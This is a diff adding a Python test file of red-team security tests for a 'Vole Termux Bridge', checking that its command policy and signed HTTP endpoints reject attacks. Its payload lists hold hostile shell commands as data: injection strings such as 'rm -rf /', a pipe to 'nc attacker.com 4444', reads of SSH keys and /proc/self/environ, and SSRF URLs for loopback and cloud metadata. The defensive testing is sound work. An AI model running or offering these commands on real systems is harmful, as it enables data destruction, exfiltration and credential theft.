@@ -1,0 +1,164 @@
+"""Adversarial Red-Team security tests for Vole Termux Bridge."""
+
+from __future__ import annotations
+
+import json
+import secrets
+import sys
+import tempfile
+import threading
+import time
+import unittest
+import urllib.error
+import urllib.request
+from http.server import ThreadingHTTPServer
+from pathlib import Path
+
+sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
+
+from policy import RiskTier, evaluate_command
+from vole_bridge import BridgeRuntime, make_handler, sign_request
+
+
+class RedTeamSecurityTests(unittest.TestCase):
+    def setUp(self) -> None:
+        self.tmp = tempfile.TemporaryDirectory()
+        self.ws = Path(self.tmp.name) / "workspace"
+        self.ws.mkdir()
+        self.secret = secrets.token_hex(32)
+        self.rt = BridgeRuntime(self.ws, self.secret)
+        self.server = ThreadingHTTPServer(("127.0.0.1", 0), make_handler(self.rt))
+        self.port = self.server.server_address[1]
+        self.thread = threading.Thread(target=self.server.serve_forever, daemon=True)
+        self.thread.start()
+
+    def tearDown(self) -> None:
+        self.server.shutdown()
+        self.server.server_close()
+        self.tmp.cleanup()
+
+    def test_shell_injection_vectors_blocked(self) -> None:
+        payloads = [
+            "ls; cat /etc/passwd",
+            "ls && rm -rf /",
+            "ls | nc attacker.com 4444",
+            "echo $(whoami)",
+            "echo `id`",
+            "cat notes.txt > /tmp/pwned",
+            "ls\nwhoami",
+            "find . -exec sh -c 'id' \\;",
+            "find . -delete",
+        ]
+        for cmd in payloads:
+            decision = evaluate_command(cmd, self.ws)
+            self.assertEqual(decision.tier, RiskTier.BLOCKED, f"Failed to block: {cmd}")
+
+    def test_secret_exfiltration_and_traversal_blocked(self) -> None:
+        payloads = [
+            "cat ../.vole_secret",
+            "cat /etc/passwd",
+            "cat /data/data/com.termux/files/home/.vole/.vole_secret",
+            "cat ~/.ssh/id_rsa",
+            "head /proc/self/environ",
+        ]
+        for cmd in payloads:
+            decision = evaluate_command(cmd, self.ws)
+            self.assertEqual(decision.tier, RiskTier.BLOCKED, f"Failed to block: {cmd}")
+
+    def test_ssrf_loopback_and_metadata_blocked(self) -> None:
+        payloads = [
+            "curl http://127.0.0.1:8765/v1/health",
+            "curl http://localhost:8765/v1/kill",
+            "curl http://169.254.169.254/latest/meta-data/",
+            "wget http://0.0.0.0:8765/v1/health",
+        ]
+        for cmd in payloads:
+            decision = evaluate_command(cmd, self.ws)
+            self.assertEqual(decision.tier, RiskTier.BLOCKED, f"Failed to block SSRF: {cmd}")
+
+    def test_child_env_does_not_leak_bridge_secret(self) -> None:
+        res = self.rt.run_command(
+            "python3 -c \"print(__import__('os').environ.get('VOLE_SECRET', 'NONE'))\"",
+            approved=True,
+        )
+        self.assertTrue(res["ok"], f"Unexpected error: {res}")
+        self.assertEqual(res["stdout"].strip(), "NONE")
+
+    def test_expired_timestamp_rejected(self) -> None:
+        stale_ts = str(int(time.time()) - 120)
+        nonce = secrets.token_hex(16)
+        sig = sign_request(self.secret, "GET", "/v1/health", stale_ts, nonce, b"")
+        req = urllib.request.Request(
+            f"http://127.0.0.1:{self.port}/v1/health",
+            method="GET",
+            headers={
+                "X-Vole-Timestamp": stale_ts,
+                "X-Vole-Nonce": nonce,
+                "X-Vole-Signature": sig,
+            },
+        )
+        with self.assertRaises(urllib.error.HTTPError) as ctx:
+            urllib.request.urlopen(req, timeout=5)
+        self.assertEqual(ctx.exception.code, 401)
+
+    def test_wrong_secret_rejected(self) -> None:
+        ts = str(int(time.time()))
+        nonce = secrets.token_hex(16)
+        sig = sign_request("wrong-secret", "GET", "/v1/health", ts, nonce, b"")
+        req = urllib.request.Request(
+            f"http://127.0.0.1:{self.port}/v1/health",
+            method="GET",
+            headers={
+                "X-Vole-Timestamp": ts,
+                "X-Vole-Nonce": nonce,
+                "X-Vole-Signature": sig,
+            },
+        )
+        with self.assertRaises(urllib.error.HTTPError) as ctx:
+            urllib.request.urlopen(req, timeout=5)
+        self.assertEqual(ctx.exception.code, 401)
+
+    def test_oversized_body_rejected(self) -> None:
+        big_body = json.dumps({"command": "a" * 140_000}).encode("utf-8")
+        ts = str(int(time.time()))
+        nonce = secrets.token_hex(16)
+        sig = sign_request(self.secret, "POST", "/v1/exec", ts, nonce, big_body)
+        req = urllib.request.Request(
+            f"http://127.0.0.1:{self.port}/v1/exec",
+            data=big_body,
+            method="POST",
+            headers={
+                "Content-Type": "application/json",
+                "X-Vole-Timestamp": ts,
+                "X-Vole-Nonce": nonce,
+                "X-Vole-Signature": sig,
+            },
+        )
+        with self.assertRaises(urllib.error.HTTPError) as ctx:
+            urllib.request.urlopen(req, timeout=5)
+        self.assertEqual(ctx.exception.code, 413)
+
+
+
+    def test_symlink_jail_escape_blocked(self) -> None:
+        link = self.ws / "innocent.txt"
+        link.symlink_to("/etc/passwd")
+        decision = evaluate_command("cat innocent.txt", self.ws)
+        self.assertEqual(decision.tier, RiskTier.BLOCKED)
+
+    def test_advanced_ssrf_bypasses_blocked(self) -> None:
+        payloads = [
+            "curl http://2130706433:8765/v1/health",
+            "curl http://0x7f000001:8765/v1/health",
+            "curl http://[::ffff:127.0.0.1]:8765/v1/health",
+            "curl file:///etc/passwd",
+            "curl -L https://example.com",
+            "ln -s /etc/passwd leak.txt",
+        ]
+        for cmd in payloads:
+            decision = evaluate_command(cmd, self.ws)
+            self.assertEqual(decision.tier, RiskTier.BLOCKED, f"Bypass not blocked: {cmd}")
+
+
+if __name__ == "__main__":
+    unittest.main()
